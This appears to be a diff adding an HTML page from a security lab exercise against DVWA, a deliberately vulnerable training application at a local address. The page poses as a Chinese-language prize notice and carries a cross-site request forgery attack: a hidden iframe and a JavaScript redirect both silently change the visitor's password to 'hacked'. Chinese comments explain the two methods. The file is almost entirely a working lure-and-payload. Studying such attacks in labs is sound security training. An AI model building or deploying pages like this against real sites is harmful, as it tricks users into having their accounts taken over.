@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>恭喜您中奖了！</title>
+</head>
+<body>
+    <h1>恭喜您中奖了！</h1>
+    <h2>正在领取奖品，请稍后...</h2>
+    <!-- 方式一：看不见的iframe或者img标签也可以，自动加载改密码 URL（老式写法）  -->
+    <iframe src="http://192.168.73.135/DVWA/vulnerabilities/csrf/?password_new=hacked&password_conf=hacked&Change=Change"
+            frameborder="0"
+            style="display: none"></iframe>
+
+    <!-- 方式二：JS 顶级跳转（现代浏览器更可靠） -->
+    <script>
+        location.href = "http://192.168.73.135/DVWA/vulnerabilities/csrf/?password_new=hacked&password_conf=hacked&Change=Change"
+    </script>
+</body>
+</html>
